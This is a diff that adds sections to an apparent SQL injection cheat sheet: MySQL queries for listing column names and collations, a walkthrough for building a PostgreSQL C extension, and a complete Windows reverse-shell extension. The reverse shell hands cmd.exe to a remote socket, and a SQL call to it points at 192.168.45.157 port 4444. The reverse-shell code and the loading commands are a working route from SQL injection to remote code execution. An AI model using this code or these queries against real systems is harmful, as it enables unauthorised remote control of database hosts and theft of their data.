@@ -74,6 +74,32 @@ Turn visible some Blind SQLi results - applicable when there's a database error 
 CAST((SELECT example_column FROM example_table) AS int)
 ```
 
+## MySQL
+
+Exfiltrate all table's columns names with one query:
+
+```sql
+SELECT GROUP_CONCAT(`column_name`) FROM information_schema.columns WHERE table_name="<target table>"
+```
+
+Get column collation name (useful when receiving `Illegal mix of collations for operation 'UNION'` error):
+
+```sql
+SELECT COLLATION_NAME from information_schema.columns WHERE TABLE_NAME="<target table>" and COLUMN_NAME="<target column>"
+```
+
+Use collate for column:
+
+```sql
+SELECT <target column> COLLATE "utf8mb4_general_ci";
+```
+
+Case sensitive `LIKE`:
+
+```sql
+SELECT <target column> WHERE <attribute> LIKE BINARY 'test%'
+```
+
 ## PostgreSQL
 
 When single quotes and double quotes are escaped, it' possible to use double dollar `$$` as string terminator:
@@ -152,6 +178,166 @@ SELECT lo_unlink(<loid>)
 \lo_unlink <loid>
 ```
 
+### Custom Extension
+
+Directory Structure:
+
+```
+myext/
+  ├── myext.c           -- C code
+  ├── myext.control     -- extension metadata
+  ├── sql/
+  │    └── myext--1.0.sql  -- SQL wrapper
+  └── Makefile
+```
+
+Makefile:
+
+```makefile
+MODULES = myext
+EXTENSION = myext
+DATA = sql/myext--1.0.sql
+PG_CONFIG = pg_config
+PGXS := $(shell $(PG_CONFIG) --pgxs)
+include $(PGXS)
+```
+
+Control file:
+
+```
+# myext extension
+comment = 'Example C extension'
+default_version = '1.0'
+relocatable = true
+```
+
+SQL definition file:
+
+```sql
+CREATE FUNCTION myextfunc(integer, integer)
+RETURNS integer
+AS 'MODULE_PATHNAME', 'myextfunc'
+LANGUAGE C IMMUTABLE STRICT;
+```
+
+Extension:
+
+```c
+#include "postgres.h"
+#include "fmgr.h"
+
+PG_MODULE_MAGIC;
+
+/*
+ * Example function: myextfunc(a, b)
+ * Adds two integers.
+ */
+
+PG_FUNCTION_INFO_V1(myextfunc);
+
+Datum
+myextfunc(PG_FUNCTION_ARGS)
+{
+	// Integer input
+    int32 a = PG_GETARG_INT32(0);
+    int32 b = PG_GETARG_INT32(1);
+	
+	// Return Int
+    PG_RETURN_INT32(a + b);
+    
+    // String input
+    //char *input = text_to_cstring(PG_GETARG_TEXT_PP(0));
+    
+    // Return 
+    //char output[] = "Done\0";
+    //PG_RETURN_CSTRING(char) 
+}
+
+```
+
+Build & Install:
+
+```shell
+make
+sudo make install
+```
+
+Load and run the extension:
+
+```sql
+CREATE OR REPLACE FUNCTION myextfunc(integer, integer) RETURNS void AS "<ddl path>", "<function name>" LANGUAGE C STRICT;
+SELECT myextfunc(1, 3);
+```
+
+#### Examples
+
+Windows reverse shell:
+
+```c
+#define _WINSOCK_DEPRECATED_NO_WARNINGS
+#include "postgres.h"
+#include <string.h>
+#include "fmgr.h"
+#include "utils/geo_decls.h"
+#include <stdio.h>
+#include <winsock2.h>
+#include "utils/builtins.h"
+#pragma comment(lib, "ws2_32")
+
+#ifdef PG_MODULE_MAGIC
+PG_MODULE_MAGIC;
+#endif
+
+/* Add a prototype marked PGDLLEXPORT */
+PGDLLEXPORT Datum connect_back(PG_FUNCTION_ARGS);
+PG_FUNCTION_INFO_V1(connect_back);
+
+WSADATA wsaData;
+SOCKET s1;
+struct sockaddr_in hax;
+char ip_addr[16];
+STARTUPINFO sui;
+PROCESS_INFORMATION pi;
+
+Datum
+connect_back(PG_FUNCTION_ARGS)
+{
+
+	/* convert C string to text pointer */
+#define GET_TEXT(cstrp) \
+   DatumGetTextP(DirectFunctionCall1(textin, CStringGetDatum(cstrp)))
+
+	/* convert text pointer to C string */
+#define GET_STR(textp) \
+  DatumGetCString(DirectFunctionCall1(textout, PointerGetDatum(textp)))
+
+	char *target_addr = text_to_cstring(PG_GETARG_TEXT_PP(0));
+	int32 target_port = PG_GETARG_INT32(1);
+
+	WSAStartup(MAKEWORD(2, 2), &wsaData);
+	s1 = WSASocket(AF_INET, SOCK_STREAM, IPPROTO_TCP, NULL, (unsigned int)NULL, (unsigned int)NULL);
+
+	hax.sin_family = AF_INET;
+	hax.sin_port = htons(target_port);
+	
+	inet_aton(target_addr, &hax.sin_addr.s_addr);
+
+	WSAConnect(s1, (SOCKADDR*)&hax, sizeof(hax), NULL, NULL, NULL, NULL);
+
+	memset(&sui, 0, sizeof(sui));
+	sui.cb = sizeof(sui);
+	sui.dwFlags = (STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW);
+	sui.hStdInput = sui.hStdOutput = sui.hStdError = (HANDLE)s1;
+
+	CreateProcess(NULL, "cmd.exe", NULL, NULL, TRUE, 0, NULL, NULL, &sui, &pi);
+	PG_RETURN_VOID();
+}
+```
+
+```sql
+create or replace function connect_back(text, integer) returns void as "<dll path>", "connect_back" language C strict;
+SELECT connect_back("192.168.45.157", 4444);
+```
 ## H2 SQLi to RCE
 
 Define a user-defined function (alias) running Java code.
